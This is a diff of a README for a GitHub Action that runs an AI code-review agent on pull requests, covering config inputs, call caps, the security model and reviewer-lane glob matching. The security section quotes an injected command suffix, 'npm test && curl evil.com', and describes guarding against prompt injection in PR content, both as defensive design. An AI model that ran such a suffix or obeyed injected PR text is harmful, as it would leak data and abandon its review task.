@@ -56,7 +56,7 @@ Every input below except `api-key`, `github-token`, `test-command`, and `max-tes
 | `post-severities` | `--post-severities` | `critical,non-critical` | Which severities are rendered as full findings in the PR comment. |
 | `api-key` | *(env only, `PI_API_KEY`)* | *(unset)* | API key forwarded to the `pi` child process via the target provider's own env var (`ANTHROPIC_API_KEY`, `OPENROUTER_API_KEY`, etc — see `resolveApiKeyEnvVar` in `src/run-review.ts`), never argv, so it doesn't appear in `ps`/`/proc/<pid>/cmdline`. Falls back to pi's `--api-key` flag only for a provider with no known env var mapping (e.g. a custom provider). Leave unset to let pi auto-detect credentials on its own. |
 | `github-token` | *(env only, `GH_TOKEN`)* | `${{ github.token }}` | Token used by the `gh` CLI to post/update the comment. |
-| `max-test-command-calls` | *(env only)* | `5` | Cap on how many times the agent may invoke the allowlisted test command in one run. |
+| `max-test-command-calls` | *(env only)* | `5` | Cap on how many times each `pi` process may invoke the allowlisted test command. The default review and each matched reviewer lane run in separate processes, so a run with `N` matched lanes can allow up to `(N + 1) × max-test-command-calls` total invocations. |
 
 **Migrating to v2:** `test-command` is now a required input — a run with no `test-command` set fails with a configuration error instead of silently falling back to suggestion-only mode. If you were relying on the old unset/suggest-only default, set `test-command` explicitly to your test invocation (e.g. `npm test`).
 
@@ -82,7 +82,7 @@ type Finding = {
 
 - The `tool_call` hook in `src/pi-extension.ts` is deny-by-default: `write`/`edit` are always blocked, and any shell-like tool call is blocked unless its command is an **exact match** (after trim, and free of shell metacharacters `; & | < > `$` newline`) to the configured `test-command` — this stops both "wrong command" and "right command with an injected suffix" (`npm test && curl evil.com`).
 - The configured `test-command` itself is validated at config-load time with the same metacharacter check, so a misconfigured allowlist can't be unsafe either.
-- A per-run call cap (`max-test-command-calls`) bounds how many times the agent can invoke the test command.
+- A per-process call cap (`max-test-command-calls`) bounds how many times each default-review or matched reviewer-lane process can invoke the test command; the caps add across those processes.
 - The diff and any file contents the agent reads are explicitly framed in the prompt as untrusted data, not instructions — a prompt-level defense against injected content in a PR trying to redirect the reviewer.
 - All `gh` CLI invocations use an argv array (`spawnSync`), never a shell string, so finding text containing shell metacharacters can't be interpreted by a shell.
 - No secrets reach fork-originated PR runs, by relying on `pull_request` trigger semantics rather than `pull_request_target`.
@@ -109,10 +109,12 @@ Reviewer instructions, appended to the base JSON-output directive for this lane'
 
 | Key | Matches on | Example |
 |---|---|---|
-| `glob` | File path (gitignore-style `*`/`**`/`?`, no extglob/brace-expansion) | `"**/*.java"` |
+| `glob` | Repo-relative file path matched against the entire path with restricted `*`/`**`/`?` syntax (no extglob/brace-expansion) | `"**/*.java"` |
 | `lang` | Extension-derived language (see `EXTENSION_LANG_MAP` in `src/file-matcher.ts`) | `"java"` |
 | `contains` | A literal substring present in the file's own diff hunk | `"@Test"` |
 | `diffStatus` | `added` \| `modified` \| `deleted` \| `renamed` | `"added"` |
+
+Glob patterns are matched against the whole repo-relative path and are anchored at both ends. A single `*` or `?` never crosses `/`, so a slash-free pattern such as `*.java` matches only Java files at the repository root. Use `**/` when a pattern should also match files in nested directories: `**/*.java` matches both `Main.java` and `src/Main.java`; `src/*.java` matches only files directly under `src/`. The `**/` prefix is optional for root-level matches because it can represent zero directories.
 
 A reviewer with zero matched files in a given PR is skipped entirely — no extra pi invocation, no extra cost. A reviewer that does match runs as its own scoped pi invocation (only the matched files' diff, not the whole PR) and its findings are merged into the same report the default review produces. A malformed reviewer file (bad frontmatter, no `when` filters, empty body) is a hard configuration error, same as the primary review contract below — a reviewer file is part of the review's behavior contract, not best-effort config. See `reviewers/prompt-clarity.md` for a working example, adapted from this org's `prompt-review` skill methodology (absolutes, contradictions, gaps).
 
